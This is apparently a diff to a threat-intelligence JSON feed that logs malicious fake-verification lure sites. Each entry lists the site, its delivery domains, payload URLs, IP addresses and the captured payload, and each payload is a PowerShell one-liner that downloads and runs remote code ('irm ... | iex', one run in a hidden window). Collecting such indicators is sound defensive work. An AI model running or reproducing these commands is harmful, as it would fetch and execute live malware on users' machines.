@@ -1,5 +1,101 @@
 [
   {
+    "UrlDomain": "slotemerald.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88"
+    ],
+    "IP": [
+      "172.67.152.118"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88"
+    ],
+    "ReportId": "cmx247pht03ir0omlmdaebhdq",
+    "ScannedAt": "2026-11-29T17:30:37.452000+00:00"
+  },
+  {
+    "UrlDomain": "smartincomeonline.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0"
+    ],
+    "IP": [
+      "198.54.125.249"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0"
+    ],
+    "ReportId": "cmx246mo503h80omloymzwh99",
+    "ScannedAt": "2026-11-29T17:29:47.136000+00:00"
+  },
+  {
+    "UrlDomain": "rawdacemetery.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/tagSdj_i8rdA6aMN=3b43dcb913814364"
+    ],
+    "IP": [
+      "192.124.249.133"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/tagSdj_i8rdA6aMN=3b43dcb913814364' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/tagSdj_i8rdA6aMN=3b43dcb913814364"
+    ],
+    "ReportId": "cmx244yfq03g60omlpf7uesof",
+    "ScannedAt": "2026-11-29T17:28:29.088000+00:00"
+  },
+  {
+    "UrlDomain": "dailvion.click",
+    "DeliveryUrl": [
+      "clk22.rest"
+    ],
+    "PayloadUrl": [
+      "https://clk22.rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://clk22[.]rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://clk22.rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8"
+    ],
+    "ReportId": "cmx244gvt03ev0oml1jlyvox0",
+    "ScannedAt": "2026-11-29T17:28:06.290000+00:00"
+  },
+  {
+    "UrlDomain": "matnesscoffee.com",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app"
+    ],
+    "PayloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win"
+    ],
+    "IP": [
+      "89.116.147.46"
+    ],
+    "Related": [],
+    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx23xm3o037u0oml286cojos",
+    "ScannedAt": "2026-11-29T17:22:46.474000+00:00"
+  },
+  {
     "UrlDomain": "www.bocugenova.it",
     "DeliveryUrl": [
       "codes-veri.beer"
